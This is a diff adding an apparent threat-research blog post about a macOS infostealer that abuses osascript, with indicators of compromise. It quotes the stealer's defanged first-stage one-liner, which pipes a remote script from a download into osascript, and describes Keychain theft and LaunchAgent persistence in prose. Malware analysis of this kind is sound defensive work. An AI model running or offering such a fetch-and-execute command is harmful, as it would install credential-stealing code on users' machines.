@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8"><title>New macOS stealer abuses osascript to grab Keychain data</title></head>
+<body>
+<nav><a href="/">Home</a> <a href="/about">About</a> <a href="https://twitter.com/example">Follow us</a></nav>
+<article>
+<h1>New macOS stealer abuses osascript to grab Keychain data</h1>
+<p>We found a new infostealer targeting macOS. The first stage is a short shell one-liner that
+pipes JavaScript for Automation (JXA) into osascript, so the script never touches disk:
+<code>curl -s hxxps://cdn-update[.]example-cdn[.]com/s | osascript -l JavaScript</code>.</p>
+<p>The JXA dropper uses the Objective-C bridge to call NSURLSession and download a second-stage
+Rust binary to /Users/Shared/.updater, then sets up persistence with a LaunchAgent at
+~/Library/LaunchAgents/com.apple.updater.plist. It prompts the user for their password with a
+fake system dialog and dumps the login Keychain.</p>
+<p>Stolen data is zipped and sent to the command-and-control server at 45.83.12.7 over HTTPS.
+The operators also used the domain stealer-drop[.]net for a backup channel.</p>
+<h2>Indicators of compromise</h2>
+<ul>
+<li>Second stage (SHA-256): 9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08</li>
+<li>Dropper script (MD5): 5d41402abc4b2a76b9719d911017c592</li>
+<li>C2: 45.83.12.7</li>
+<li>Internal test box seen in logs (not malicious): 192.168.1.20</li>
+<li>Backup: stealer-drop[.]net</li>
+<li>Payload file: updater.sh</li>
+</ul>
+<p>See MITRE ATT&amp;CK T1059.002 for background on AppleScript abuse.</p>
+</article>
+<footer>Copyright Example Threat Research. Contact press@feeds.example.com.</footer>
+</body></html>
